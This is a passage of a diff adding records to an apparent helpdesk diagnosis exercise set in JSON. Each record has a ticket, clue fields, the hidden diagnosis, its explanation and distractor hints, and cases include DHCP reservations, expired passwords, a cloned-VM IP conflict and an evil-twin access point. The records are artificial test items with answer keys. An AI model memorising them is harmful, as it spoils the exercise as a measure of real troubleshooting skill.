+    "remote": "PRN-F2-01 config page: IP 10.40.1.143, boot method DHCP.",
+    "logs": "PRINT01: spooler running, no errors. 5 queues show 'Offline'; the other 23 queues are printing."
+   },
+   "key": [
+    "chg",
+    "svc"
+   ],
+   "why": "The DHCP migration dropped the printer reservations, so when their leases renewed the printers got new addresses from the pool. The print server's TCP/IP ports still point at the old reserved addresses. Recreate the reservations (or update the ports), then power-cycle the printers.",
+   "lesson": "Several printers offline at once after a DHCP change: compare each queue's port IP with the printer's config page. Reservations are easy to lose in a migration; export and import them with the scopes.",
+   "topics": [
+    "Printing",
+    "DHCP"
+   ],
+   "near": {
+    "spooler": "The spooler is fine: 23 other queues print. What's different about these five?"
+   }
+  },
+  {
+   "id": "hd-0106",
+   "dx": "pw_expired",
+   "from": "Leo, Design (Mac user)",
+   "subj": "Mac won't connect to the design share any more",
+   "body": "Finder keeps telling me my name or password is wrong when I connect to the design share on files02. I use my Mac for everything and I haven't changed anything.",
+   "c": {
+    "ad": "net user leo.marsh /domain\nAccount active               Yes\nAccount expires              Never\nPassword last set            05/09/2026 09:14:22\nPassword expires             04/12/2026 09:14:22\nLast logon                   04/12/2026 08:58:10",
+    "logs": "FILES02 Security log, Event 4625: An account failed to log on. Account Name: leo.marsh  Failure Reason: The specified account's password has expired.  Status: 0xC000006E  Sub Status: 0xC0000071",
+    "change": "\"No... the Windows people got some 'change your password' pop-up last week, I think? Not me, I'm on a Mac.\"",
+    "others": "Windows users in Design open \\\\files02\\design fine.",
+    "remote": "You delete the Keychain entry for files02 and he types his password by hand: same error."
+   },
+   "key": [
+    "ad",
+    "logs"
+   ],
+   "why": "His password reached the 90-day maximum on Friday. Domain-joined Windows PCs warn about this days ahead, but a Mac that never logs on to the domain gets no warning, and SMB authentication refuses an expired password (sub status 0xC0000071). He changes it (self-service portal or a Windows PC) and updates the Keychain.",
+   "lesson": "Users who never sign in to a domain-joined Windows PC never see the expiry warning. When authentication suddenly fails, check 'Password expires' or the 4625 sub status (0xC0000071 = password expired).",
+   "topics": [
+    "Active Directory",
+    "macOS",
+    "SMB"
+   ],
+   "near": {
+    "stale_creds": "He deleted the saved Keychain item and typed it fresh. Is the password itself still valid?"
+   }
+  },
+  {
+   "id": "hd-0107",
+   "dx": "ip_conflict",
+   "from": "Marta, Web team",
+   "subj": "Intranet flips between the live pages and a half-built copy",
+   "body": "The intranet keeps switching between the real pages and what looks like our unfinished test version from the redesign. Refresh a few times and it changes. Different people see different versions.",
+   "c": {
+    "remote": "Core switch ARP history for 10.50.1.30: 00-50-56-9a-11-02 (10:02) → 00-50-56-9a-7c-41 (10:04) → 00-50-56-9a-11-02 (10:06) ...",
+    "svc": "vCenter: 00-50-56-9a-11-02 = WEB03 (live). 00-50-56-9a-7c-41 = WEB03-redesign, cloned from WEB03 this morning and powered on with the same static IP 10.50.1.30.",
+    "logs": "WEB03 System log, Tcpip Event 4199: The system detected an address conflict for IP address 10.50.1.30 with the system having network hardware address 00-50-56-9A-7C-41.",
+    "dns": "intranet.corp.example → 10.50.1.30 (single A record, correct).",
+    "chg": "No change logged. The web developer cloned the VM without a change request."
+   },
+   "key": [
+    "remote",
+    "svc"
+   ],
+   "why": "The developer cloned the live web server, and the clone kept the same static IP. Both VMs now answer ARP for 10.50.1.30, so clients flip between them. Shut down the clone, give it a new address (re-IP before connecting it to the network), then power it back on.",
+   "lesson": "Clones keep their static IP. Content that randomly flips between two versions behind one IP means two hosts answer for that address: check the ARP/MAC history.",
+   "topics": [
+    "Networking",
+    "Virtualization"
+   ],
+   "near": {
+    "browser_cache": "Different people see it flip on refresh, and the switch sees two MACs for one IP. It isn't the browser."
+   }
+  },
+  {
+   "id": "hd-0108",
+   "dx": "license",
+   "from": "Ruth, Operations Analyst",
+   "subj": "Power BI won't let me share my dashboard",
+   "body": "I built a dashboard for the ops managers in Power BI. When I try to share it, it tells me I need to upgrade. My manager says she can't see it either. Rahul in my team shares his all the time.",
+   "c": {
+    "ad": "M365 admin center → Ruth Ellis → Licenses and apps: Microsoft 365 E3 ✓, Power BI (free) ✓, Power BI Pro ✗.",
+    "error": "Power BI service: the Share button opens an 'Upgrade to Power BI Pro' prompt. The report lives in Ruth's 'My workspace', which is on shared (not Premium) capacity.",
+    "others": "Rahul has a Power BI Pro licence. The ops managers also have Pro.",
+    "chg": "Billing → Power BI Pro: 40 purchased, 31 assigned. Subscription active."
+   },
+   "key": [
+    "ad",
+    "error"
+   ],
+   "why": "Sharing content in Power BI needs a Pro (or Premium Per User) licence unless the workspace is on Premium capacity. Ruth only has the free licence, so she can build reports but not share them. Seats are available: assign her a Pro licence.",
+   "lesson": "Feature missing or 'upgrade' prompts for one user only: compare their assigned licences with a colleague who can do it. Free tiers often allow creating but not sharing.",
+   "topics": [
+    "Microsoft 365",
+    "Licensing",
+    "Power BI"
+   ],
+   "near": {
+    "group_missing": "It isn't a permission on the report: the app is asking her to upgrade her own account.",
+    "share_perms": "This isn't a file share. Power BI is asking her to upgrade."
+   }
+  },
+  {
+   "id": "hd-0109",
+   "dx": "driver",
+   "from": "Ewan, Engineering",
+   "subj": "Blue screen 2-3 times a day when copying big files",
+   "body": "My desktop keeps blue-screening, usually when I copy large drawings to or from the project share. It restarts on its own and I lose whatever I was doing. Started this week.",
+   "c": {
+    "logs": "System log, Event 1001 (BugCheck): The computer has rebooted from a bugcheck. The bugcheck was: 0x000000d1 (0x0000000000000010, 0x0000000000000002, 0x0000000000000000, 0xfffff8063a2b14c7). A dump was saved in: C:\\Windows\\MEMORY.DMP.",
+    "remote": "WinDbg !analyze -v on MEMORY.DMP:\nDRIVER_IRQL_NOT_LESS_OR_EQUAL (d1)\nIMAGE_NAME:  e1d68x64.sys\nMODULE_NAME: e1d68x64",
+    "chg": "CHG-3088 (Monday): Intel Ethernet driver update pushed to all Engineering desktops by Configuration Manager to fix a Wake-on-LAN issue.",
+    "res": "Windows Memory Diagnostic (extended, 2 passes): no errors found. Disk SMART healthy. CPU and RAM usage normal before each crash.",
+    "others": "Three other Engineering desktops of the same model logged the same bugcheck since Monday."
+   },
+   "key": [
+    "remote",
+    "chg"
+   ],
+   "why": "Every crash is the same bugcheck with the Intel Ethernet driver as the faulting module, it started the day that driver was pushed, and it happens under heavy network load. The memory test is clean. Roll back the network driver on the affected desktops and stop the deployment.",
+   "lesson": "Read the dump: !analyze names the faulting driver. A consistent driver module in every crash, starting right after that driver changed, is a driver fault, not RAM.",
+   "topics": [
+    "Windows",
+    "Drivers",
+    "BSOD"
+   ],
+   "near": {
+    "faulty_ram": "Memory tests are clean and every dump blames the same network driver."
+   }
+  },
+  {
+   "id": "hd-0110",
+   "dx": "totp_clock",
+   "from": "Warehouse supervisor",
+   "subj": "Warehouse tablet numbers stopped working after the long weekend",
+   "body": "We keep a tablet in the office that gives us the six-digit sign-in numbers for the stock system. Its battery went flat over the long weekend. Since we charged it, the numbers never work and nobody can get in.",
+   "c": {
+    "clock": "Tablet status bar: 00:47, Wed 1 Jan 2020. Automatic date & time ON, but the tablet is kept in airplane mode (no network at all) by site policy, so it can't sync. Real time: 07:52 Mon.",
+    "remote": "You watch the supervisor type a fresh number with 20 seconds left: 'Invalid verification number'. The stock system password itself is accepted on the first screen.",
+    "ad": "Stock system: the shared warehouse login's token was enrolled on this tablet in 2024. No changes since.",
+    "change": "\"Nothing changed! We just charged it.\""
+   },
+   "key": [
+    "clock"
+   ],
+   "why": "With the battery fully drained the tablet lost its clock and booted at a default date. Kept offline in airplane mode, it never gets the real time back, so it generates codes for a time years ago. Set the time (briefly connect it or set it by hand to the correct time) and the numbers work again.",
+   "lesson": "TOTP needs the right time on the token device. Offline devices can't correct their own clock; after a dead battery, check the date first.",
+   "topics": [
+    "MFA",
+    "Time"
+   ],
+   "near": {
+    "pw_expired": "The password is accepted. It's the second step that fails."
+   }
+  },
+  {
+   "id": "hd-0111",
+   "dx": "gpu_failing",
+   "from": "Ingrid, Product Design",
+   "subj": "CAD PC crashes when I spin big models",
+   "body": "My CAD workstation blue-screens when I rotate a large assembly. Small parts are fine. IT already reinstalled the display software twice and it's still happening.",
+   "c": {
+    "logs": "System log, Event 1001 (BugCheck): The bugcheck was: 0x00000116 (VIDEO_TDR_FAILURE). Faulting module nvlddmkm.sys. 7 crashes in 10 days.",
+    "change": "\"They tried the newest version and then the certified CAD version from last year. Clean installs both times. Same crash.\"",
+    "res": "GPU vendor stress test: screen freezes and the PC bugchecks after 90 seconds. CPU stress test (30 min): stable. Memory diagnostic: no errors.",
+    "remote": "You swap in a spare card of the same model from stores: three days of heavy CAD work, no crashes. The original card crashes a different PC within 2 minutes of the stress test.",
+    "chg": "No other changes to the workstation in the last year."
+   },
+   "key": [
+    "change",
+    "remote"
+   ],
+   "why": "VIDEO_TDR_FAILURE means the graphics card stopped responding and couldn't be reset. It happens with two different, clean-installed driver versions, only under heavy GPU load, and the card fails in another PC too, while a spare card is stable. The card itself is failing: replace it.",
+   "lesson": "A display crash that survives clean installs of different driver versions and follows the card to another machine is hardware. Swap tests beat guesswork.",
+   "topics": [
+    "Hardware",
+    "BSOD"
+   ],
+   "near": {
+    "driver": "Two different driver versions, both clean, same crash. And the card crashes a second PC. Is it really the software?"
+   }
+  },
+  {
+   "id": "hd-0112",
+   "dx": "printer_ip",
+   "from": "Ian, Office Manager",
+   "subj": "Brand new copier and nobody can print to it",
+   "body": "The leasing company swapped our old copier for a new one yesterday. Scanning to email works on the new one, but every print job just sits there with 'Offline'.",
+   "c": {
+    "chg": "Vendor visit 04/12: old MFP removed, new MFP (same model family) installed. Vendor note: 'network set to DHCP'.",
+    "svc": "DHCP01 leases: new MAC 00-26-73-5e-11-c8, hostname MFP-OFFICE, 10.40.2.131. Old reservation 10.40.2.60 tied to the old unit's MAC.",
+    "ping": "From PRINT01: 10.40.2.60 (queue port): Request timed out. 10.40.2.131: Reply, TTL=64.",
+    "others": "Everyone printing to that queue gets 'Offline'. Other printers fine.",
+    "logs": "PRINT01 spooler running, other queues printing. Driver for the queue matches the new model family."
+   },
+   "key": [
+    "svc",
+    "ping"
+   ],
+   "why": "The new copier has a different MAC address, so it didn't get the old reservation and took 10.40.2.131 from the pool. The print queue's port still points at 10.40.2.60, where nothing answers. Move the reservation to the new MAC (or change the port) and the queue comes back.",
+   "lesson": "DHCP reservations are tied to a MAC address: replacement hardware needs the reservation updated. 'Scanning works, printing offline' means the device is on the network, just not where the queue expects.",
+   "topics": [
+    "Printing",
+    "DHCP"
+   ],
+   "near": {
+    "printer_driver": "The driver matches and jobs never reach the device at all. Where is the queue sending them?"
+   }
+  },
+  {
+   "id": "hd-0113",
+   "dx": "computer_disabled",
+   "from": "Bea, Payroll",
+   "subj": "IT swapped Joe's PC and now MINE is broken",
+   "body": "Our IT person replaced Joe's PC yesterday. This morning my PC, which nobody touched, says the trust relationship with the domain failed when I log in. Joe's new one works fine.",
+   "c": {
+    "chg": "Task REF-221 (yesterday): replace PC-PAY-0421 (Joe) with PC-PAY-0533; disable the old computer object.",
+    "ad": "Get-ADComputer -Filter 'Name -like \"PC-PAY-04*\"' -Properties Enabled,Description | ft Name,Enabled,Description\nName        Enabled Description\nPC-PAY-0412   False Replaced - disabled by m.jones 05/12\nPC-PAY-0421    True Payroll - Joe",
+    "remote": "Sticker on Bea's PC: PC-PAY-0412. Local admin login works; the network adapter has a valid address and the DCs reply to ping.",
+    "logs": "Bea's PC, System log: NETLOGON Event 3210: This computer could not authenticate with \\\\DC02.corp.example, a Windows domain controller for domain CORP, and therefore this computer might deny logon requests.",
+    "clock": "PC clock matches DC02."
+   },
+   "key": [
+    "chg",
+    "ad"
+   ],
+   "why": "The technician disabled PC-PAY-0412 (Bea's) instead of PC-PAY-0421 (Joe's old PC): the names differ only by swapped digits. A disabled computer account can't authenticate to the domain, so logon fails with the trust message. Re-enable 0412 and disable 0421.",
+   "lesson": "When one PC suddenly 'loses its trust' the day after someone else's hardware swap, look at the computer object's Enabled flag and description. Check names twice before disabling objects.",
+   "topics": [
+    "Active Directory"
+   ],
+   "near": {
+    "trust_broken": "Nothing is wrong with this PC's machine password. Someone changed its computer object."
+   }
+  },
+  {
+   "id": "hd-0114",
+   "dx": "driver",
+   "from": "Chloe, Customer Success",
+   "subj": "No wireless networks listed at all",
+   "body": "My laptop doesn't show any wireless networks any more, the icon has just gone from the corner. It's fine when I plug into the dock. My colleague next to me is on the network without problems.",
+   "c": {
+    "ipcfg": "ipconfig /all lists 'Ethernet adapter Ethernet 3' (dock) with a valid corporate address. There is no 'Wireless LAN adapter' section at all.",
+    "remote": "Device Manager → Network adapters → Intel(R) Wi-Fi 6E AX211 160MHz (yellow triangle): 'This device cannot start. (Code 10)'. Driver tab: Driver Date 25/11/2026, 'Roll Back Driver' available. Airplane mode is off.",
+    "chg": "The OEM update utility ran on this laptop on Tuesday and installed a new wireless driver plus a BIOS update.",
+    "others": "Other laptops on the same floor and access point are fine; two other laptops that got the same driver on Tuesday have the same symptom.",
+    "logs": "System log: Kernel-PnP Event 411: Device PCI\\VEN_8086&DEV_51F1... had a problem starting."
+   },
+   "key": [
+    "remote",
+    "chg"
+   ],
+   "why": "Tuesday's OEM update installed a wireless driver that fails to start the adapter (Code 10), so Windows has no Wi-Fi interface at all. Nothing is wrong with the network or the access point. Roll back the driver and hold that version back in the update tool.",
+   "lesson": "When a network interface disappears from ipconfig, look in Device Manager before blaming the network. A Code 10 right after a driver update means roll back first.",
+   "topics": [
+    "Drivers",
+    "Wireless"
+   ],
+   "near": {
+    "wifi_guest": "She isn't on the wrong network: the laptop has no wireless adapter working at all."
+   }
+  },
+  {
+   "id": "hd-0115",
+   "dx": "pw_expired",
+   "from": "Paul, Infrastructure",
+   "subj": "Jump host says the Local Security Authority cannot be contacted",
+   "body": "Trying to RDP to JUMP01 with my admin account and I get 'An authentication error has occurred. The Local Security Authority cannot be contacted.' My normal account RDPs to my desktop fine. Are the DCs ok?",
+   "c": {
+    "ad": "Get-ADUser adm-pwhite -Properties PasswordLastSet,PasswordExpired,LastLogonDate\nPasswordLastSet : 01/09/2026 10:02:13\nPasswordExpired : True\nLastLogonDate   : 28/08/2026 16:40:55",
+    "svc": "DC01 and DC02: green. dcdiag clean. Other admins are on JUMP01 right now.",
+    "remote": "Signing in with adm-pwhite at the console of a lab VM (no NLA) shows: 'The user's password must be changed before signing in.'",
+    "clock": "Paul's PC and JUMP01 both match DC01's time."
+   },
+   "key": [
+    "ad",
+    "remote"
+   ],
+   "why": "Paul's separate admin account is used so rarely that its password expired without him noticing. With Network Level Authentication the RDP client must authenticate before a session exists, so it can't show the change-password screen and reports the confusing LSA error instead. Change the admin password (console, Ctrl+Alt+Del or a reset) and RDP works.",
+   "lesson": "An RDP 'Local Security Authority cannot be contacted' error with NLA, when the DCs are fine, is often an expired or must-change password. Rarely used admin accounts expire quietly: check them first.",
+   "topics": [
+    "Active Directory",
+    "Remote Desktop"
+   ],
+   "near": {
+    "dc_unreachable": "The DCs are healthy and other admins are working. Look at this particular account."
+   }
+  },
+  {
+   "id": "hd-0116",
+   "dx": "mailbox_full",
+   "from": "Victor, Sales Director",
+   "subj": "Nothing leaves my Outbox since this morning",
+   "body": "Every email I write sits in the Outbox. I can still read new emails coming in. I've closed and reopened Outlook twice and even tried from my phone, which also won't send.",
+   "c": {
+    "svc": "Get-MailboxStatistics victor.hale | fl TotalItemSize\nTotalItemSize : 99.21 GB (106,526,471,690 bytes)\nGet-Mailbox victor.hale | fl *Quota\nIssueWarningQuota        : 98 GB\nProhibitSendQuota        : 99 GB\nProhibitSendReceiveQuota : 100 GB",
+    "error": "Outlook shows a yellow 'Mailbox full' warning bar above the inbox.",
+    "res": "Laptop: C: 61% free. Outlook OST file 51 GB (Cached Exchange Mode, sync window 12 months).",
+    "others": "Rest of the sales team send normally. Exchange Online service health: no incidents.",
+    "change": "\"I never delete anything. I've had the same mailbox for 14 years.\""
+   },
+   "key": [
+    "svc",
+    "error"
+   ],
+   "why": "His mailbox has passed the 99 GB 'prohibit send' limit but not yet the 100 GB 'prohibit send and receive' limit, so he can still receive but nothing can be sent, from any device. The phone failing too rules out the PC and its cache. Clean up, or enable an archive with a retention policy.",
+   "lesson": "Exchange quotas are tiered: warning, then prohibit send, then prohibit send and receive. 'Can receive but can't send from any device' fits the middle tier.",
+   "topics": [
+    "Exchange Online",
+    "Email"
+   ],
+   "near": {
+    "ost_corrupt": "His phone can't send either, so it isn't the PC's cache. Look at the server side.",
+    "disk_full": "The laptop has plenty of space. Which other storage has a limit?"
+   }
+  },
+  {
+   "id": "hd-0117",
+   "dx": "pending_reboot",
+   "from": "Omar, Finance (home worker)",
+   "subj": "VPN app updated itself and now won't connect",
+   "body": "The VPN client updated itself on Tuesday and now when I press Connect it says it can't find its virtual adapter. I never shut the laptop down, I just close the lid, so I haven't touched anything.",
+   "c": {
+    "logs": "Application log, MsiInstaller Event 1033: Windows Installer installed the product. Product Name: Corp VPN Client. Product Version: 6.2.1. Installation success or error status: 3010.",
+    "res": "Task Manager → Performance → CPU: Up time 16:04:51:20. Registry: HKLM\\SYSTEM\\CurrentControlSet\\Control\\Session Manager → PendingFileRenameOperations present.",
+    "remote": "Device Manager → Network adapters: 'Corp VPN Virtual Adapter' not listed. Connect → 'Virtual adapter not found.'",
+    "others": "Everyone else who got 6.2.1 on Tuesday connects normally.",
+    "ipcfg": "Home Wi-Fi 192.168.1.23/24, gateway and DNS reachable."
+   },
+   "key": [
+    "logs",
+    "res"
+   ],
+   "why": "The new VPN client installed with exit code 3010, which means 'success, but a restart is required'. The new virtual adapter driver only takes its place after that restart, and the laptop has been running for 16 days. A restart finishes the install.",
+   "lesson": "MSI exit code 3010 = installed, restart required. Before troubleshooting a freshly updated client, check uptime and pending-restart markers.",
+   "topics": [
+    "Windows",
+    "VPN",
+    "Software deployment"
+   ],
+   "near": {
+    "vpn_client_cert": "The client can't even find its adapter, so it never gets as far as presenting a certificate."
+   }
+  },
+  {
+   "id": "hd-0118",
+   "dx": "wifi_guest",
+   "from": "Daniel, Executive Assistant",
+   "subj": "Nobody can cast to the boardroom screen since the builders",
+   "body": "Since the ceiling work in the boardroom, nobody can share their laptop to the big screen. The screen shows its 'ready to present' page with a room code, but our laptops never find it.",
+   "c": {
+    "remote": "The presentation receiver's settings → Network: SSID OFFICE-GUEST, IP 172.20.41.9/22.",
+    "chg": "Facilities job FAC-778: ceiling replaced in the boardroom; the AV contractor factory-reset the presentation receiver and set it up again 'using the network password on the reception sign'.",
+    "ipcfg": "Laptops in the room: SSID CORP-SECURE, 10.30.12.x/22.",
+    "svc": "Wireless controller: OFFICE-GUEST has client isolation on and no route to corporate VLANs (by design).",
+    "others": "Casting works fine in the other meeting rooms."
+   },
+   "key": [
+    "remote",
+    "chg"
+   ],
+   "why": "After the factory reset the contractor joined the receiver to the guest network, which is isolated from the corporate network by design. Laptops on CORP-SECURE can't discover or reach it. Move the receiver back to the corporate (or AV) network.",
+   "lesson": "'Can't find the device' after someone re-setup: check which network the device itself is on. Guest networks are deliberately isolated from corporate devices.",
+   "topics": [
+    "Wireless",
+    "AV"
+   ],
+   "near": {
+    "firewall_rule": "The isolation between guest and corporate is intended. The question is why the receiver is on the guest side."
+   }
+  },
+  {
+   "id": "hd-0119",
+   "dx": "recipient_typo",
+   "from": "Natalie, Sales",
+   "subj": "My quote to a new customer bounced",
+   "body": "I sent a quote to a new customer and got an error back within a minute. I copied his address off his business card. Other customers receive my emails fine. Is our email broken?",
+   "c": {
+    "error": "Undeliverable: Remote server returned '550 5.4.310 DNS domain fabirkam.example does not exist'.",
+    "remote": "Address on the business card: j.berg@fabrikam.example. Address in Natalie's sent email: j.berg@fabirkam.example.",
+    "dns": "nslookup -type=mx fabrikam.example → mail.fabrikam.example. nslookup -type=mx fabirkam.example → Non-existent domain.",
+    "svc": "Message trace: other external messages from Natalie today: Delivered. SPF/DKIM pass."
+   },
+   "key": [
+    "error",
+    "remote"
+   ],
+   "why": "Two letters in the customer's domain are swapped. That domain doesn't exist in DNS, so Exchange can't find a mail server for it and bounces with 5.4.310. Resend to the correct address and clear the wrong one from autocomplete.",
+   "lesson": "Read the NDR code: 5.4.310 / 'DNS domain does not exist' means the domain part of the address is wrong. Compare the address character by character with the source.",
+   "topics": [
+    "Email",
+    "DNS"
+   ],
+   "near": {
+    "spf_fail": "SPF passes and other customers receive her mail. The bounce says the domain doesn't exist.",
+    "blocklisted": "Nobody rejected us: the domain itself doesn't exist."
+   }
+  },
+  {
+   "id": "hd-0120",
+   "dx": "runaway_log",
+   "from": "Monitoring alert",
+   "subj": "DOCKER02 /var at 100%, containers restarting",
+   "body": "ALERT: DOCKER02 filesystem /var 100% used (threshold 90%). 4 containers in restart loop. Customer API health check failing.",
+   "c": {
+    "res": "du -xh --max-depth=3 /var/lib/docker | sort -h | tail -3\n2.1G  /var/lib/docker/overlay2\n118G  /var/lib/docker/containers/6f2c9e.../\n121G  /var/lib/docker\nls -lh: 6f2c9e...-json.log  118G",
+    "logs": "docker logs --tail 3 notifier (container 6f2c9e...):\nERROR redis connection refused redis:6379 retrying\nERROR redis connection refused redis:6379 retrying\nERROR redis connection refused redis:6379 retrying\n(about 4,000 lines per second since 02:10)",
+    "svc": "docker info | grep 'Logging Driver' → Logging Driver: json-file. /etc/docker/daemon.json has no log-opts (no max-size / max-file).",
+    "chg": "02:05 last night: redis container moved to a new host as part of CHG-3150; notifier's config still points at the old name."
+   },
+   "key": [
+    "res",
+    "svc"
+   ],
+   "why": "After Redis moved, the notifier container retries in a tight loop and logs every failure. Docker's default json-file driver keeps container logs forever unless max-size is set, so one log file grew to 118 GB and filled /var, taking the other containers down. Fix the notifier's config, truncate the log, and set log-opts max-size/max-file in daemon.json.",
+   "lesson": "Docker's json-file logs have no size limit by default. Always set max-size and max-file (or use another log driver), and check /var/lib/docker/containers when /var fills.",
+   "topics": [
+    "Docker",
+    "Linux",
+    "Logging"
+   ],
+   "near": {
+    "service_crashed": "The containers restart because the disk is full. What filled it?",
+    "disk_full": "The disk is full, but what is writing so much?"
+   }
+  },
+  {
+   "id": "hd-0121",
+   "dx": "dhcp_exhausted",
+   "from": "Service desk lead",
+   "subj": "Late arrivals on floors 2-3 have no network",
+   "body": "Since about 9:15 everybody arriving at floors 2 and 3 gets 'No internet' on their laptop, docked or not. People who were in early are working. Rebooting the laptops changes nothing.",
+   "c": {
+    "ipcfg": "Late arrival's laptop: Autoconfiguration IPv4 Address 169.254.17.203, no default gateway, no DNS servers.",
+    "svc": "DHCP01 (holds 80% of the range, 10.20.0.10-10.20.3.179): powered off since Saturday, failed PSU (monitoring alert unacknowledged). DHCP02 (20% split, 10.20.3.180-10.20.3.254): 75 of 75 addresses leased.",
+    "logs": "DHCP02 System log, DHCP-Server Event 1063: There are no IP addresses available for lease in the scope or superscope \"10.20.0.0\".",
+    "chg": "No changes this month. Design note from 2019: 'split scope 80/20 between DHCP01 and DHCP02 for resilience'.",
+    "ping": "Early arrivals reach the gateway and file servers normally."
+   },
+   "key": [
+    "svc",
+    "logs"
+   ],
+   "why": "The scope was split 80/20 between two servers. DHCP01 died at the weekend, so only DHCP02's 75 addresses were left; the first 75 people in got them and everyone after that gets no offer and falls back to 169.254.x.x. Fix DHCP01 (or temporarily widen DHCP02's range) and move to proper DHCP failover.",
+   "lesson": "Split scopes only give you the backup server's share of addresses when the primary is down. 169.254.x.x plus a 100% scope on the surviving server is exhaustion; use DHCP failover instead.",
+   "topics": [
+    "DHCP",
+    "Resilience"
+   ],
+   "near": {
+    "service_crashed": "The working DHCP server is running fine. It has simply run out of addresses."
+   }
+  },
+  {
+   "id": "hd-0122",
+   "dx": "cron_tz",
+   "from": "Danielle, Inventory Planning",
+   "subj": "Stock export arrives an hour early since the clocks changed",
+   "body": "Since the clocks went back, the morning stock export arrives at 7:00 instead of 8:00, before the night shift's last pallets are booked, so the numbers are always short.",
+   "c": {
+    "clock": "timedatectl on STOCK01:\n      Local time: Fri 2026-12-04 12:03:10 UTC\n       Time zone: Etc/UTC (UTC, +0000)\nSystem clock synchronized: yes",
+    "svc": "crontab -l -u stock:\n0 12 * * * /opt/stock/export.sh   # 8am New York",
+    "logs": "/var/log/syslog: CRON[22817]: (stock) CMD (/opt/stock/export.sh) at 12:00:01 every day; no failures.",
+    "chg": "The crontab entry was added on 16/06/2026, during summer time (New York = UTC−4).",
+    "others": "Night shift confirms the last pallets are booked by 07:40."
+   },
+   "key": [
+    "clock",
+    "svc"
+   ],
+   "why": "The server runs in UTC and the entry was written in June as '12:00 UTC = 8am New York' (UTC−4). UTC has no daylight saving, so since New York moved to UTC−5 on 1 November, 12:00 UTC is 7am local. Use CRON_TZ=America/New_York with 0 8 * * * so it follows daylight saving.",
+   "lesson": "A job written as a UTC equivalent of a local time drifts by an hour twice a year. Schedule in the zone that matters (CRON_TZ / TZ) instead of converting by hand.",
+   "topics": [
+    "Linux",
+    "Scheduling",
+    "Time"
+   ],
+   "near": {
+    "clock_skew": "The clock is synchronized and correct. It just doesn't observe daylight saving."
+   }
+  },
+  {
+   "id": "hd-0123",
+   "dx": "split_tunnel",
+   "from": "Joanna, HR",
+   "subj": "HR system says access denied when I work from home",
+   "body": "The HR system says access denied when I'm at home, even with the VPN connected. In the office it works perfectly. It started last week, before that home was fine too.",
+   "c": {
+    "error": "HR SaaS login page: 'Access denied: sign-in from your IP address is not allowed by your organisation's policy.'",
+    "remote": "With the VPN connected, an IP-check page shows 198.51.100.77 (her home ISP), not the office egress address 203.0.113.10.",
+    "ipcfg": "route print (VPN connected): 10.0.0.0/8 via the VPN adapter; 0.0.0.0/0 via 192.168.1.1 (home router).",
+    "chg": "Last Tuesday the HR admin enabled 'IP allowlist: 203.0.113.10/32' in the HR SaaS security settings.",
+    "ad": "Account fine, MFA fine; the same account works from the office."
+   },
+   "key": [
+    "remote",
+    "ipcfg"
+   ],
+   "why": "The VPN only carries company networks (10.0.0.0/8), so internet traffic, including the HR SaaS, goes straight out of her home connection. Since the HR system now only allows the office's public IP, home sign-ins are refused. Add the SaaS provider's addresses to the VPN's tunnelled routes (or allow the VPN egress) rather than removing the allowlist.",
+   "lesson": "With split tunnelling, SaaS traffic leaves from the user's home IP. If a service allowlists the office IP, route it through the tunnel; an IP-check page shows which path you're really on.",
+   "topics": [
+    "VPN",
+    "SaaS"
+   ],
+   "near": {
+    "firewall_rule": "Our firewall never sees the traffic. Which public IP does the HR system actually see?",
+    "conditional_access": "The block comes from the HR system's own IP allowlist, and her account is fine."
+   }
+  },
+  {
+   "id": "hd-0124",
+   "dx": "mitm",
+   "from": "Security team",
+   "subj": "Odd certificate prompt in the ground-floor café",
+   "body": "Several staff say their laptops asked 'Continue connecting?' with some certificate details while they were in the café downstairs. They clicked Connect, typed their password, and then had no internet.",
+   "c": {
+    "remote": "Screenshot from a user: 'Continue connecting? If you expect to find CORP-SECURE in this location, go ahead and connect. Otherwise, it may be a different network with the same name.' Certificate details: issued to radius.corp-secure.net by the same name (self-signed). Our NPS certificate is nps01.corp.example, issued by Corp Issuing CA.",
+    "svc": "Wireless controller rogue detection: SSID CORP-SECURE broadcast by unknown BSSID 02:1a:7e:44:90:3c on channel 6, strongest at our AP in the café corridor. Not one of our access points.",
+    "logs": "Entra sign-in logs: 3 of the affected users have failed sign-ins from an unfamiliar IP an hour later; one succeeded and was blocked by MFA.",
+    "chg": "No wireless or NPS changes this quarter.",
+    "ipcfg": "One affected laptop, still connected: 10.0.0.23/24, gateway 10.0.0.1. Not a corporate range or our guest range."
+   },
+   "key": [
+    "remote",
+    "svc"
+   ],
+   "why": "Someone is broadcasting a fake access point with our corporate SSID (an evil twin). Laptops that accepted its self-signed certificate sent the users' credentials to the attacker's RADIUS server, which is now trying them. Reset the affected passwords, revoke sessions, track down the rogue AP, and enforce server certificate validation in the Wi-Fi profile so users can't click through.",
+   "lesson": "A 'Continue connecting?' certificate prompt on a known corporate network means the RADIUS server isn't the one the device trusts. Pin the server name and CA in the Wi-Fi profile, and treat the credentials as compromised.",
+   "topics": [
+    "Security",
+    "Wireless",
+    "802.1X"
+   ],
+   "near": {
+    "wifi_guest": "They aren't on our guest network either: that address range belongs to someone else's access point.",
+    "phish": "The credentials were stolen, but not by email. Look at how the laptops were tricked."
+   }
+  },
+  {
+   "id": "hd-0125",
+   "dx": "license",
+   "from": "Felix, Operations (moved from Legal)",
+   "subj": "Acrobat only lets me read PDFs now",
+   "body": "Since I moved from Legal to Operations, Acrobat opens PDFs but Edit, Combine Files and Redact all show a little lock or ask me to buy something. Last week I could do all of that.",
+   "c": {
+    "chg": "HR change 01/12: Felix moved from Legal to Operations. AD group membership updated automatically: removed from 'SG-Legal', added to 'SG-Operations'.",
+    "ad": "Adobe Admin Console → Users → Felix: product profiles: none. The 'Acrobat Pro - Legal' profile is synced from the AD group 'SG-Legal'. Operations has no Acrobat Pro profile.",
+    "error": "In Acrobat: Help → About shows 'Acrobat Reader'. Edit PDF: 'Upgrade to edit text and images in PDFs.'",
+    "others": "Colleagues still in Legal use all the Pro tools normally.",
+    "remote": "Signing out and back in to Acrobat with his work account: same result."
+   },
+   "key": [
+    "chg",
+    "ad"
+   ],
+   "why": "His Acrobat Pro entitlement came from membership of SG-Legal through a synced product profile. The department move removed him from that group, so Adobe dropped his Pro assignment and Acrobat fell back to Reader. Request Acrobat Pro for him under Operations (or add him to the right profile).",
+   "lesson": "Group-driven licensing follows group membership: a move between departments can silently remove a product. When features vanish after a role change, check how that product's licence is assigned.",
+   "topics": [
+    "Licensing",
+    "Identity"
+   ],
+   "near": {
+    "office_activation": "He's signed in with the right account. The account itself has no Pro product any more."
+   }
+  },
+  {
+   "id": "hd-0126",
+   "dx": "recipient_typo",
+   "from": "Martin, Purchasing",
